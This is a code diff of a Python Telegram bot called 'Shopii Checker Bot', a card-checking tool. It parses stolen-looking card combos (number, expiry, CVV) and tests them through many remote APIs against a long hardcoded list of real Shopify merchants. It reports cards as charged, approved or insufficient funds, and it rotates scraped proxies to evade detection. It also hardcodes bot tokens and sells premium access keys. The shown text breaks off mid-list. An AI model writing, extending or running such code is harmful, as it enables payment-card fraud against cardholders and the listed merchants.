@@ -1,1147 +1,1368 @@
-import os
-import re
-import io
-import time
-import json
-import queue
-import random
-import secrets
-import threading
-import requests
-import telebot
-from telebot import types
-from concurrent.futures import ThreadPoolExecutor
+#!/usr/bin/env python3
+"""
+Shopii Checker Bot — full rewrite
+Fixes:
+  - ADMIN_IDS parse bug fixed
+  - bot name + admin name auto-detected from Telegram at startup
+  - admin-only proxy add (/addpxy)
+  - /chk shows inline buttons: Check with Proxy / Check without Proxy
+  - concurrent lock: one /chk per user at a time
+  - 3DS_REQUIRED classified as approved (live)
+  - error auto-recheck once with next API
+  - separate Admin UI panel (/admin) with extra buttons
+"""
+import asyncio, base64, hashlib, itertools, json, logging, os, random, re, string, time
 from datetime import datetime, timezone, timedelta
+from typing import Optional
+import aiohttp
+from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup, Message, BotCommand
+from telegram.ext import (
+    Application, CommandHandler, ContextTypes,
+    MessageHandler, CallbackQueryHandler, filters,
+)
+from telegram.constants import ParseMode
+import sqlite3, threading
 
-# ==================== CONFIG ====================
-BOT_TOKEN = os.getenv("BOT_TOKEN", "8832919810:AAFeP925STQ41x7ruXc9Ra5-rfApymW3mx0")
-ADMIN_ID = 6566026385
+# ─── CONFIG ───────────────────────────────────────────────────────────────────
+BOT_TOKEN  = os.environ.get("BOT_TOKEN",  "9088285296:AAGoEmICz2ft5eBNrlmteudGTuE99R3B1TI")
+ADMIN_IDS  = [int(x) for x in os.environ.get("ADMIN_IDS", "6566026385").split(",") if x.strip().isdigit()]
 
-API_FILE     = "apis.json"
-PROXY_FILE   = "proxies.json"
-SITE_FILE    = "sites.json"
-USER_FILE    = "users.json"
-KEY_FILE     = "keys.json"
-PREMIUM_FILE = "premiums.json"
+# filled at startup via getMe / getChat
+BOT_NAME   = os.environ.get("BOT_NAME",  "")   # auto-detected
+OWNER_NAME = os.environ.get("OWNER_NAME","")   # auto-detected from first admin ID
 
-CARD_TIMEOUT       = 60
-PROGRESS_REFRESH   = 2.5
-PROXY_FAST_WORKERS = 15
-PROXY_FAST_TIMEOUT = 8
-PROXY_FULL_WORKERS = 10
+API_TIMEOUT = 60
+MAX_THREADS = 10
+IST         = timezone(timedelta(hours=5, minutes=30))
 
-PREMIUM_TIERS = {
-    "basic":    {"days": 7},
-    "standard": {"days": 30},
-    "premium":  {"days": 90},
-}
-TIER_LABELS = {
-    "basic":    "🥉 Basic",
-    "standard": "🥈 Standard",
-    "premium":  "💎 Premium",
-}
-
-bot = telebot.TeleBot(BOT_TOKEN)
-
-try:
-    bot_info = bot.get_me()
-    CREDIT = f"@{bot_info.username}" if bot_info.username else "@ZYELEO"
-except Exception:
-    CREDIT = "@ZYELEO"
-
-# ==================== GLOBAL STOP ====================
-STOP_CHECKER     = threading.Event()
-STOP_PROXY_CHECK = threading.Event()
-STOP_SCRAPE      = threading.Event()
-
-# ==================== STATE ====================
-def load_json(file, default=None):
-    if default is None: default = []
-    if os.path.exists(file):
-        try:
-            with open(file, 'r') as f:
-                data = json.load(f)
-                if isinstance(data, list): return list(dict.fromkeys(data))
-                if isinstance(data, dict): return data
-        except: pass
-    return default
-
-def save_json(file, data):
-    with open(file, 'w') as f: json.dump(data, f, indent=4)
-
-API_BASES = load_json(API_FILE, [
-    "https://shopify-api-b6yt.onrender.com",
-    "https://shopiv2.onrender.com",
-    "https://shopiv3.onrender.com",
-    "https://shpiapi.onrender.com",
-    "https://shpiapi-1.onrender.com",
-    "https://shpiapi-2.onrender.com",
-    "https://shpiapi-3.onrender.com",
-    "https://shpiapi-4.onrender.com",
-    "https://shpiapi-5.onrender.com",
-    "https://shpiapi-6.onrender.com",
-    "https://shpiapi-7.onrender.com",
-    "https://shpiapi-8.onrender.com",
-    "https://shpiapi-9.onrender.com",
-    "https://shpiapi-10.onrender.com",
-    "https://shpiapi-11.onrender.com",
-    "https://shpiapi-12.onrender.com",
-    "https://shpiapi-13.onrender.com",
-    "https://shpiapi-14.onrender.com",
-    "https://shpiapi-15.onrender.com",
-    "https://shpiapi-16.onrender.com",
-    "https://shpiapi-17.onrender.com",
-    "https://shpiapi-18.onrender.com",
-    "https://shpiapi-19.onrender.com",
-    "https://shpiapi-20.onrender.com",
-    "https://shpiapi-21.onrender.com",
-    "https://shpiapi-22.onrender.com",
-    "https://shpiapi-23.onrender.com",
-    "https://shpiapi10.onrender.com",
-    "https://shpiapi11.onrender.com",
-    "https://shpiapi12.onrender.com",
-    "https://shpiapi13.onrender.com",
-    "https://shpiapi9.onrender.com",
-    "https://shpiapi8.onrender.com",
-    "https://shpiapi7.onrender.com",
-    "https://shpiapi6.onrender.com",
-    "https://shpiapi5.onrender.com",
-    "https://shpiapi4.onrender.com",
-    "https://shpiapi3.onrender.com",
-])
-
-PROXIES  = load_json(PROXY_FILE, [])
-SITES    = load_json(SITE_FILE, ["yeezy.com", "skims.com"])
-USERS    = load_json(USER_FILE, [])
-KEYS     = load_json(KEY_FILE, {})
-PREMIUMS = load_json(PREMIUM_FILE, {})
-
-proxy_idx = 0
-site_idx  = 0
-user_states   = {}
-pending_files = {}
-pending_scrape = {}
-
-# ==================== ROLE / PREMIUM ====================
-def is_admin(uid): return uid == ADMIN_ID
-
-def track_user(uid):
-    if uid == ADMIN_ID: return
-    if uid not in USERS:
-        USERS.append(uid)
-        save_json(USER_FILE, USERS)
-
-def is_premium(uid):
-    if uid == ADMIN_ID: return True, "admin"
-    p = PREMIUMS.get(str(uid))
-    if not p: return False, None
-    if time.time() > p.get("expires", 0): return False, "expired"
-    return True, p.get("tier", "basic")
-
-def premium_tier_label(uid):
-    if uid == ADMIN_ID: return "👑 Admin"
-    ok, tier = is_premium(uid)
-    if ok: return TIER_LABELS.get(tier, "❓")
-    return "🚫 Free"
-
-# ==================== KEY GEN / REDEEM ====================
-def _seg():
-    return "".join(secrets.choice("ABCDEFGHJKLMNPQRSTUVWXYZ23456789") for _ in range(4))
-
-def gen_key(tier="premium", days=None):
-    if tier not in PREMIUM_TIERS: return None
-    days = days or PREMIUM_TIERS[tier]["days"]
-    key = f"{_seg()}-{_seg()}-{_seg()}"
-    while key in KEYS:
-        key = f"{_seg()}-{_seg()}-{_seg()}"
-    now = int(time.time())
-    KEYS[key] = {
-        "tier": tier, "days": days,
-        "created": now,
-        "expires": now + (days * 86400),
-        "redeemed_by": None,
-        "max_uses": 1, "uses": 0,
-    }
-    save_json(KEY_FILE, KEYS)
-    return key
-
-def redeem_key(key, uid):
-    key = key.strip().upper()
-    if key not in KEYS: return False, "❌ Invalid key."
-    k = KEYS[key]
-    if k["uses"] >= k["max_uses"]: return False, "❌ Key already used."
-    if time.time() > k["expires"]: return False, "❌ Key expired."
-    if k["redeemed_by"] and k["redeemed_by"] != uid:
-        return False, "❌ Key belongs to another user."
-    k["redeemed_by"] = uid
-    k["uses"] += 1
-    save_json(KEY_FILE, KEYS)
-    PREMIUMS[str(uid)] = {"tier": k["tier"], "expires": k["expires"], "redeemed_key": key}
-    save_json(PREMIUM_FILE, PREMIUMS)
-    exp_str = datetime.fromtimestamp(k["expires"]).strftime("%Y-%m-%d %H:%M")
-    return True, f"✅ **Redeemed!**\n\n💎 Tier: **{TIER_LABELS.get(k['tier'], k['tier'])}**\n⏳ Expires: `{exp_str}`"
-
-# ==================== HELPERS ====================
-FIRE = ["🔥", "🔥", "💥", "🔥", "✨"]
-
-def get_next_proxy():
-    global proxy_idx
-    if not PROXIES: return None
-    p = PROXIES[proxy_idx % len(PROXIES)]; proxy_idx += 1
-    return p
-
-def get_next_site():
-    global site_idx
-    if not SITES: return "yeezy.com"
-    s = SITES[site_idx % len(SITES)]; site_idx += 1
-    return s
-
-def parse_combos(text):
-    pattern = re.compile(r'([a-zA-Z0-9.-]+\.[a-zA-Z]{2,})\s*[|:,]\s*(\d{13,19}\|\d{1,2}\|\d{2,4}\|\d{3,4})')
-    combos = set()
-    for line in text.splitlines():
-        line = line.strip()
-        if not line: continue
-        m = pattern.search(line)
-        if m: combos.add((m.group(1).lower(), m.group(2)))
-        else:
-            cm = re.search(r'(\d{13,19}\|\d{1,2}\|\d{2,4}\|\d{3,4})', line)
-            if cm: combos.add(("RANDOM_SITE", cm.group(1)))
-    return list(combos)
-
-def get_bin_info(cc):
-    try:
-        r = requests.get(f"https://lookup.binlist.net/{cc[:6]}", headers={"Accept-Version":"3"}, timeout=5)
-        if r.status_code == 200:
-            d = r.json()
-            scheme = d.get("scheme","UNKNOWN").upper()
-            type_  = d.get("type","UNKNOWN").upper()
-            level  = d.get("brand","UNKNOWN").upper()
-            bank   = d.get("bank",{}).get("name","UNKNOWN").upper()
-            cname  = d.get("country",{}).get("name","UNKNOWN").upper()
-            cemoji = d.get("country",{}).get("emoji","🏳️")
-            return f"{scheme} - {type_} - {level}", bank, f"{cname} {cemoji}"
-    except: pass
-    return "-", "-", "-"
-
-# ==================== HIT FORMAT ====================
-def generate_hit_message(combo, site, res_code, price, gate, proxy="None", product="-"):
-    bin_info, bank, country = get_bin_info(combo)
-    if res_code == "ORDER_PAID":           title = "🔥 𝗖𝗛𝗔𝗥𝗚𝗘𝗗 💎"
-    elif res_code == "INSUFFICIENT_FUNDS": title = "💳 𝗜𝗡𝗦𝗨𝗙𝗙𝗜𝗖𝗜𝗘𝗡𝗧 𝗙𝗨𝗡𝗗𝗦 ✅"
-    elif res_code == "APPROVED":           title = "✅ 𝗔𝗣𝗣𝗥𝗢𝗩𝗘𝗗"
-    else:                                  title = f"🔥 {res_code}"
-
-    style = random.randint(1, 3)
-    if style == 1:
-        return (f"{title}\n\n"
-                f"[💎] 𝖢𝖺𝗋𝖽 - `{combo}`\n"
-                f"[💎] 𝖦𝖺𝗍𝖾𝗐𝖺𝗒 - {gate}\n"
-                f"[💎] 𝖯𝗋𝗈𝖽𝗎𝖼𝗍 - {product}\n"
-                f"[💎] 𝖠𝗆𝗈𝗎𝗇𝗍 - {price}$\n"
-                f"[💎] 𝖱𝖾𝗌𝗉𝗈𝗇𝗌𝖾 - {res_code}\n"
-                f"[💎] 𝖲𝗂𝗍𝖾 - {site}\n"
-                f"[💎] 𝖯𝗋𝗈𝗑𝗒 - {proxy}\n\n"
-                f"[🔎] 𝖡𝗂𝗇 - {bin_info}\n"
-                f"[🔎] 𝖡𝖺𝗇𝗄 - {bank}\n"
-                f"[🔎] 𝖢𝗈𝗎𝗇𝗍𝗋𝗒 - {country}\n\n"
-                f"👾 𝖣𝖾𝗏𝖾𝗅𝗈𝗉𝖾𝗋 ➜ {CREDIT} ✅")
-    elif style == 2:
-        return (f"{title}\n"
-                "╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾\n"
-                f"💳 `{combo}`\n"
-                "╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾\n"
-                f"ᴘʀᴏᴅᴜᴄᴛ {product}\n"
-                f"ᴀᴍᴏᴜɴᴛ ${price} 💸\n"
-                f"ɢᴀᴛᴇ {gate}\n"
-                f"ꜱɪᴛᴇ {site}\n"
-                f"ᴘʀᴏxʏ {proxy}\n"
-                f"ʙɪɴ {bin_info}\n"
-                f"ʙᴀɴᴋ {bank} 💳\n"
-                f"ᴄᴏᴜɴᴛʀʏ {country}\n"
-                f"ʀᴇѕᴘᴏɴѕᴇ {res_code}\n"
-                "╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾╾\n"
-                f"ᴄʜᴇᴄᴋᴇʀ {CREDIT} 👤")
-    else:
-        return (f"{title}\n"
-                "━━━━━━━━━━━━━━━\n"
-                f"Card ━ `{combo}`\n"
-                f"Gateway ━ {gate}\n"
-                f"Product ━ {product}\n"
-                f"Response ━ {res_code}\n"
-                f"Price ━ ${price}\n"
-                f"Site ━ {site}\n"
-                f"Proxy ━ {proxy}\n"
-                "━━━━━━━━━━━━━━━\n"
-                f"BIN: {bin_info}\n"
-                f"Bank: {bank}\n"
-                f"Country: {country}\n\n"
-                f"💠 {CREDIT}")
-
-# ==================== PROXY CHECKER ====================
-PROXY_TYPE_ICONS = {"HTTP":"🌐","HTTPS":"🔒","SOCKS4":"🧦","SOCKS5":"🧦"}
-
-def _geo_lookup(ip):
-    try:
-        r = requests.get(f"http://ip-api.com/json/{ip}?fields=status,countryCode", timeout=4)
-        if r.status_code == 200:
-            d = r.json()
-            if d.get("status") == "success" and d.get("countryCode"):
-                cc = d["countryCode"].upper()
-                flag = "".join(chr(0x1F1E6 + ord(c) - ord('A')) for c in cc if 'A' <= c <= 'Z')
-                return cc, flag or "🏳️"
-    except: pass
-    return "??", "🏳️"
-
-def _normalize_proxy(proxy):
-    raw = proxy.strip()
-    m = re.match(r"^(\w+)://(.+)$", raw)
-    scheme, host = (m.group(1).lower(), m.group(2)) if m else ("http", raw)
-    ip_port = host.split("@")[-1]
-    if ":" not in ip_port: return scheme, None, None, None
-    ip, port = ip_port.rsplit(":", 1)
-    if not port.isdigit(): return scheme, None, None, None
-    sm = {"http":"http","https":"https","socks4":"socks4","socks5":"socks5"}
-    scheme = sm.get(scheme, "http")
-    return scheme, f"{scheme}://{host}", ip, int(port)
-
-def check_single_proxy(proxy, timeout=6):
-    scheme, proxy_url, ip, port = _normalize_proxy(proxy)
-    if not proxy_url: return None
-    for ts in [scheme] + (["socks5","socks4"] if scheme == "http" else []):
-        try_url = f"{ts}://{proxy_url.split('://',1)[1]}"
-        try:
-            t0 = time.time()
-            r = requests.get("http://ip-api.com/json/?fields=status,query",
-                             proxies={"http": try_url, "https": try_url}, timeout=timeout)
-            lat = int((time.time() - t0) * 1000)
-            if r.status_code == 200 and r.json().get("status") == "success":
-                ip_out = r.json().get("query", ip)
-                cc, flag = _geo_lookup(ip_out)
-                return {"proxy":proxy,"scheme":ts.upper(),"ip":ip,"port":port,
-                        "latency":lat,"country":cc,"flag":flag,"alive":True}
-        except: continue
-    return None
-
-def _format_proxy_line(e):
-    icon = PROXY_TYPE_ICONS.get(e["scheme"], "🌐")
-    return (f"🌍 `{e['ip']}:{e['port']}`\n"
-            f"      {icon} **{e['scheme']}** • ⚡ {e['latency']}ms • {e.get('flag','🏳️')} **{e.get('country','??')}**")
-
-def proxy_check_thread(msg, proxies_to_check):
-    STOP_PROXY_CHECK.clear()
-    total = len(proxies_to_check)
-    if total == 0:
-        bot.edit_message_text("❌ No proxies.", chat_id=msg.chat.id, message_id=msg.message_id); return
-    alive, dead, done = [], 0, 0
-    lock = threading.Lock(); start = time.time()
-
-    def prog():
-        pct = int((done/total)*100) if total else 0
-        bar = "█"*int(pct/10) + "░"*(10-int(pct/10))
-        return (f"🔍 **Checking Proxies**\n📊 `[{bar}]` {pct}%\n"
-                f"📥 {done}   ✅ {len(alive)}   ❌ {dead}\n"
-                f"⏱️ {time.time()-start:.1f}s\n💠 {CREDIT}")
-
-    def worker(p):
-        nonlocal done, dead
-        if STOP_PROXY_CHECK.is_set(): return
-        r = check_single_proxy(p, timeout=PROXY_FAST_TIMEOUT)
-        with lock:
-            done += 1
-            if r: alive.append(r)
-            else: dead += 1
-            if done % 10 == 0 or done == total:
-                try: bot.edit_message_text(prog(), chat_id=msg.chat.id, message_id=msg.message_id, parse_mode='Markdown')
-                except: pass
-
-    with ThreadPoolExecutor(max_workers=PROXY_FULL_WORKERS) as ex:
-        list(ex.map(worker, proxies_to_check))
-
-    alive.sort(key=lambda x: x["latency"])
-    global PROXIES
-    PROXIES = [a["proxy"] for a in alive]
-    save_json(PROXY_FILE, PROXIES)
-
-    header = (f"🚀 **Check results** • {time.time()-start:.1f}s\n"
-              f"📥 {total}  ✅ {len(alive)}  ❌ {dead}\n")
-    if not alive:
-        bot.edit_message_text(header + "❌ _No alive._\n💠 " + CREDIT,
-                              chat_id=msg.chat.id, message_id=msg.message_id,
-                              reply_markup=proxy_menu(), parse_mode='Markdown'); return
-    PAGE = 20
-    pages = [alive[i:i+PAGE] for i in range(0, len(alive), PAGE)]
-    first = [header] + [_format_proxy_line(e) for e in pages[0]]
-    if len(pages) > 1: first.append(f"… +{len(alive)-PAGE}")
-    first.append(f"💠 {CREDIT}")
-    try:
-        bot.edit_message_text("\n".join(first), chat_id=msg.chat.id, message_id=msg.message_id,
-                              reply_markup=proxy_menu(), parse_mode='Markdown')
-    except: pass
-    for idx, page in enumerate(pages[1:], 2):
-        lines = [f"📄 **Page {idx}/{len(pages)}**"] + [_format_proxy_line(e) for e in page] + [f"💠 {CREDIT}"]
-        try:
-            bot.send_message(msg.chat.id, "\n".join(lines), parse_mode='Markdown'); time.sleep(0.6)
-        except: pass
-
-def fast_check_and_save(msg, raw, limit):
-    STOP_PROXY_CHECK.clear()
-    sample = random.sample(raw, min(limit, len(raw)))
-    total = len(sample)
-    alive, dead, done = [], 0, 0
-    lock = threading.Lock(); start = time.time()
-
-    def prog():
-        pct = int((done/total)*100) if total else 0
-        bar = "█"*int(pct/10) + "░"*(10-int(pct/10))
-        return (f"⚡ **Fast Proxy Check**\n📊 `[{bar}]` {pct}%\n"
-                f"📥 {done}/{total}  ✅ {len(alive)}  ❌ {dead}\n"
-                f"⏱️ {time.time()-start:.1f}s\n💠 {CREDIT}")
-
-    def worker(p):
-        nonlocal done, dead
-        if STOP_PROXY_CHECK.is_set(): return
-        r = check_single_proxy(p, timeout=PROXY_FAST_TIMEOUT)
-        with lock:
-            done += 1
-            if r: alive.append(r)
-            else: dead += 1
-            if done % 15 == 0 or done == total:
-                try: bot.edit_message_text(prog(), chat_id=msg.chat.id, message_id=msg.message_id, parse_mode='Markdown')
-                except: pass
-
-    with ThreadPoolExecutor(max_workers=PROXY_FAST_WORKERS) as ex:
-        list(ex.map(worker, sample))
-
-    alive.sort(key=lambda x: x["latency"])
-    global PROXIES
-    before = len(PROXIES)
-    for a in alive:
-        if a["proxy"] not in PROXIES: PROXIES.append(a["proxy"])
-    save_json(PROXY_FILE, PROXIES)
-    added = len(PROXIES) - before
-    bot.edit_message_text(
-        f"⚡ **Fast Check Done**\n📥 Checked: `{total}`\n✅ Alive: `{len(alive)}`\n"
-        f"❌ Dead: `{dead}`\n🆕 Added: `{added}`\n📦 Pool: `{len(PROXIES)}`\n"
-        f"⏱️ {time.time()-start:.1f}s\n💠 {CREDIT}",
-        chat_id=msg.chat.id, message_id=msg.message_id,
-        reply_markup=proxy_menu(), parse_mode='Markdown')
-
-# ==================== SCRAPERS ====================
-PROXY_SOURCES = [
-    "https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/http.txt",
-    "https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/socks4.txt",
-    "https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/socks5.txt",
-    "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies/http.txt",
-    "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies/socks4.txt",
-    "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies/socks5.txt",
-    "https://raw.githubusercontent.com/ShiftyTR/Proxy-List/master/http.txt",
-    "https://raw.githubusercontent.com/hookzof/socks5_list/master/proxy.txt",
-    "https://raw.githubusercontent.com/clarketm/proxy-list/master/proxy-list-raw.txt",
-    "https://api.proxyscrape.com/v2/?request=getproxies&protocol=http&timeout=10000&country=all&ssl=all&anonymity=all",
-    "https://api.proxyscrape.com/v2/?request=getproxies&protocol=socks4&timeout=10000&country=all",
-    "https://api.proxyscrape.com/v2/?request=getproxies&protocol=socks5&timeout=10000&country=all",
+APIS = [
+    "https://shopify-api-b6yt.onrender.com","https://shopiv2.onrender.com",
+    "https://shopiv3.onrender.com","https://shpiapi.onrender.com",
+    "https://shpiapi-1.onrender.com","https://shpiapi-2.onrender.com",
+    "https://shpiapi-3.onrender.com","https://shpiapi-4.onrender.com",
+    "https://shpiapi-5.onrender.com","https://shpiapi-6.onrender.com",
+    "https://shpiapi-7.onrender.com","https://shpiapi-8.onrender.com",
+    "https://shpiapi-9.onrender.com","https://shpiapi-10.onrender.com",
+    "https://shpiapi-11.onrender.com","https://shpiapi-12.onrender.com",
+    "https://shpiapi-13.onrender.com","https://shpiapi-14.onrender.com",
+    "https://shpiapi-15.onrender.com","https://shpiapi-16.onrender.com",
+    "https://shpiapi-17.onrender.com","https://shpiapi-18.onrender.com",
+    "https://shpiapi-19.onrender.com","https://shpiapi-20.onrender.com",
+    "https://shpiapi-21.onrender.com","https://shpiapi-22.onrender.com",
+    "https://shpiapi-23.onrender.com","https://shpiapi10.onrender.com",
+    "https://shpiapi11.onrender.com","https://shpiapi12.onrender.com",
+    "https://shpiapi13.onrender.com","https://shpiapi9.onrender.com",
+    "https://shpiapi8.onrender.com","https://shpiapi7.onrender.com",
+    "https://shpiapi6.onrender.com","https://shpiapi5.onrender.com",
+    "https://shpiapi4.onrender.com","https://shpiapi3.onrender.com",
 ]
-PROXY_LINE = re.compile(r'^(\d{1,3}\.){3}\d{1,3}:\d{2,5}$')
 
-def scrape_proxies_thread(msg):
-    STOP_SCRAPE.clear()
-    bot.edit_message_text("🕷️ **Scraping Proxies…**", chat_id=msg.chat.id, message_id=msg.message_id, parse_mode='Markdown')
-    found, ok = set(), 0
-    for i, src in enumerate(PROXY_SOURCES):
-        if STOP_SCRAPE.is_set(): break
+HARDCODED_SITES = [
+    'https://tileboom.myshopify.com', 'https://shopifyrebellion.gg', 'https://kukkiakids-us.myshopify.com', 'https://boparfum.myshopify.com', 'https://htfmerch.com', 'https://fountpaper.myshopify.com',
+    'https://www.kandiesworld.com', 'https://ir-robot.myshopify.com', 'https://3e37aa.myshopify.com', 'https://3rd-act.myshopify.com', 'https://eurowiseoffroad.myshopify.com', 'https://simple-alchemy-co.myshopify.com',
+    'https://makeuperaserofficial.myshopify.com', 'https://shopsalus.com', 'https://dailysmarket-fargo.myshopify.com', 'https://zdmb0k-20.myshopify.com', 'https://www.pipsticks.com', 'https://papanicholas-coffee.myshopify.com',
+    'https://fillaree.myshopify.com', 'https://tfg-dp.myshopify.com', 'https://stationery-pal.myshopify.com', 'https://shop.amandatrumpower.com', 'https://super-tots.com', 'https://funsquadmerch.myshopify.com',
+    'https://hoytdesign.myshopify.com', 'https://pacific-rink-supply.myshopify.com', 'https://aramara-beauty.myshopify.com', 'https://twentythirdpublications.myshopify.com', 'https://womanails.myshopify.com', 'https://effersan.myshopify.com',
+    'https://www-smudgeink-com.myshopify.com', 'https://foos-gear.myshopify.com', 'https://276ec8.myshopify.com', 'https://puskasplastics.myshopify.com', 'https://shopcolumbiasc.com', 'https://janitorial-superstore.myshopify.com',
+    'https://threadedleather.myshopify.com', 'https://knotanotherhat.myshopify.com', 'https://indigo-private-label.myshopify.com', 'https://piranhasunglasses.myshopify.com', 'https://2-moms-craft-shack.myshopify.com', 'https://midnightreaders.myshopify.com',
+    'https://dorksofthunder.com', 'https://hotbyd.myshopify.com', 'https://the-childrens-bible-club-bookstore.myshopify.com', 'https://yaya-marias.myshopify.com', 'https://facepaint-com.myshopify.com', 'https://sandiaseeds.myshopify.com',
+    'https://grafletics.myshopify.com', 'https://thewoodenwickco.myshopify.com', 'https://shopnemba.myshopify.com', 'https://skullshaver.com', 'https://muscadine-bloodline.myshopify.com', 'https://lfla.myshopify.com',
+    'https://all-things-stairs.myshopify.com', 'https://goddess-creations-8093.myshopify.com', 'https://www.vanderslicekustomshop.com', 'https://northstar-bison.myshopify.com', 'https://heartfeltmelts.myshopify.com', 'https://v-lock.myshopify.com',
+    'https://scorenn.com', 'https://microfiberwholesale.myshopify.com', 'https://nana-joes-granola.myshopify.com', 'https://msmakeupoem-odm.myshopify.com', 'https://fomato.myshopify.com', 'https://mparts2.myshopify.com',
+    'https://thedumbwireless-9805.myshopify.com', 'https://snakeclamp.myshopify.com', 'https://www.nightingaleicecream.com', 'https://arkansas-outdoor-power-equipment.myshopify.com', 'https://blackflys.myshopify.com', 'https://miamifruit.myshopify.com',
+    'https://exotac.myshopify.com', 'https://the-daggerfish-gear-co.myshopify.com', 'https://shopsenior.myshopify.com', 'https://www.coleyhome.com', 'https://2c61ab-4.myshopify.com', 'https://the-rusted-garden.myshopify.com',
+    'https://bxsie.com', 'https://unpakful.com', 'https://bates-college-store.myshopify.com', 'https://sqft-decatur.myshopify.com', 'https://pearsonranchjerky.com', 'https://siskiyou-seeds.myshopify.com',
+    'https://the56shop.myshopify.com', 'https://pipsticks.com', 'https://indianaheirlooms.myshopify.com', 'https://raisingcanesgear.com', 'https://frame-my-mirror.myshopify.com', 'https://homespunmn.myshopify.com',
+    'https://zhi-tea.myshopify.com', 'https://shoppartyhaus.myshopify.com', 'https://usamm-llc.myshopify.com', 'https://the-paper-store-and-more.myshopify.com', 'https://california-balloons-by-roxy.myshopify.com', 'https://oddbirdgifts.com',
+    'https://spartan-camera.myshopify.com', 'https://labellesgeneralstore.myshopify.com', 'https://seedville-usa.myshopify.com', 'https://birdsong-identiflyer.myshopify.com', 'https://martha-ash.myshopify.com', 'https://experimental-farm-network-seeds.myshopify.com',
+    'https://vitruvi.myshopify.com', 'https://royal-glitz-bling.myshopify.com', 'https://spacefoxcoffee.com', 'https://merry-mailers.myshopify.com', 'https://www.pentel.com', 'https://store.wikimedia.org',
+    'https://cutenenithings.myshopify.com', 'https://northcircleseeds2.myshopify.com', 'https://humdrum-paper.myshopify.com', 'https://gomable-com.myshopify.com', 'https://www.pearsonranchjerky.com', 'https://gnat-and-bee.myshopify.com',
+    'https://sunsetviewandrose.myshopify.com', 'https://missjonesbakingco.myshopify.com', 'https://crimsonandclover.myshopify.com', 'https://hunt-lift-eat.myshopify.com', 'https://storysupplyco.com', 'https://thecatholicgiftstore.com',
+    'https://idaho-candy-co.myshopify.com', 'https://www.storysupplyco.com', 'https://jungle-jim-s-accessory-products.myshopify.com', 'https://zipupzipper.myshopify.com', 'https://lola-products.myshopify.com', 'https://urban-artifact.myshopify.com',
+    'https://ae79f4-c7.myshopify.com', 'https://smart-recovery-usa-shop.myshopify.com', 'https://fit-flavors.myshopify.com', 'https://honz1.myshopify.com', 'https://conjurings-of-a-witch.myshopify.com', 'https://6b2b6d.myshopify.com',
+    'https://www.shopisabellerose.com', 'https://shop.amnestyusa.org', 'https://fishpond-dev.myshopify.com', 'https://scrapbooking-for-less.myshopify.com', 'https://6bff84.myshopify.com', 'https://sophie-tivona-illustration.myshopify.com',
+    'https://trailblazing-tails.myshopify.com', 'https://geffenbaby-com.myshopify.com', 'https://midwest-discounters.myshopify.com', 'https://york-pecan-company.myshopify.com', 'https://sunnies-shades-htx.myshopify.com', 'https://terragentle-com.myshopify.com',
+    'https://b79152-3.myshopify.com', 'https://iowa-ribbon-and-bows.myshopify.com', 'https://hit-box-arcade.myshopify.com', 'https://softtouchnailproducts.com', 'https://oak-hill-at-berry-gift-shop.myshopify.com', 'https://greensproutsbaby.myshopify.com',
+    'https://merch.momsrising.org', 'https://the-matt-butler.myshopify.com', 'https://editionnaam.com', 'https://printed-tp.myshopify.com', 'https://www.fitzwrightfire.com', 'https://crownpointgraphics.myshopify.com',
+    'https://abbey-bike-works.myshopify.com', 'https://wardmaps.myshopify.com', 'https://findbuytool.myshopify.com', 'https://auntie-k-candy.myshopify.com', 'https://top-of-the-mornin-coffee.myshopify.com', 'https://smul.myshopify.com',
+    'https://kickapoo-coffee.myshopify.com', 'https://the-blackunicorn-shop.myshopify.com', 'https://urbanwalls.myshopify.com', 'https://twobigblondes.myshopify.com', 'https://dalen-products-store.myshopify.com', 'https://prairieroadorganic-co.myshopify.com',
+    'https://mystic-elements.myshopify.com', 'https://the-okayest-hunter.myshopify.com', 'https://spunkypup.com', 'https://rothmetalflake-com.myshopify.com', 'https://eyurs-usa.myshopify.com', 'https://cheapsprinklersbackup.myshopify.com',
+    'https://shopharbouroutdoor.myshopify.com', 'https://stamford-shades.myshopify.com', 'https://all-through-the-night.myshopify.com', 'https://lk-top-coats.myshopify.com', 'https://tiantibooks.myshopify.com', 'https://meliorameansbetter.com',
+    'https://humper-bumper.myshopify.com', 'https://shire-post-mint.myshopify.com', 'https://vanderslicekustomshop.com', 'https://353398.myshopify.com', 'https://2ef7c6-2.myshopify.com', 'https://now-linens.myshopify.com',
+    'https://frank-lloyd-wright-store.myshopify.com', 'https://hightide-store-dtla.myshopify.com', 'https://www.torchwarriorwear.com', 'https://49df00-3.myshopify.com', 'https://gloco-beauty.myshopify.com', 'https://louisianatrophies.com',
+    'https://dreamingoftheseafabrics.com', 'https://lizzies-all-natural-products.myshopify.com', 'https://idealelectricalmerch.myshopify.com', 'https://stoneridgebooks.com', 'https://the-markham-farm.myshopify.com', 'https://h2oaudio.myshopify.com',
+    'https://pen-and-pine.myshopify.com', 'https://www-rainliving-com.myshopify.com', 'https://tru-colour-bandages.myshopify.com', 'https://petra-tools.myshopify.com', 'https://three-main.myshopify.com', 'https://12timbers.myshopify.com',
+    'https://alis-organics-2.myshopify.com', 'https://the-coin-supply-store.myshopify.com', 'https://namesforgood.myshopify.com', 'https://farmfreshvintagefinds.myshopify.com', 'https://simoneone.myshopify.com', 'https://boowan-nicole.myshopify.com',
+    'https://prettyusefulco.myshopify.com', 'https://pkdotbiz.myshopify.com', 'https://sprezzi-fashion.myshopify.com', 'https://ddir.store', 'https://moon-guide.myshopify.com', 'https://some-call-me-crunchy-essential-oil-creations.myshopify.com',
+    'https://cabotcheese.myshopify.com', 'https://2d73ac-26.myshopify.com', 'https://www.roosroast.com', 'https://race-ready-obstacles.myshopify.com', 'https://www.ooweeproducts.com', 'https://lupita-aide-dreams.myshopify.com',
+    'https://shop.theelectricbrewery.com', 'https://artistcolette.myshopify.com', 'https://deca-images.myshopify.com', 'https://wkuz.myshopify.com', 'https://spearphish-general-store.myshopify.com', 'https://hifi-live.myshopify.com',
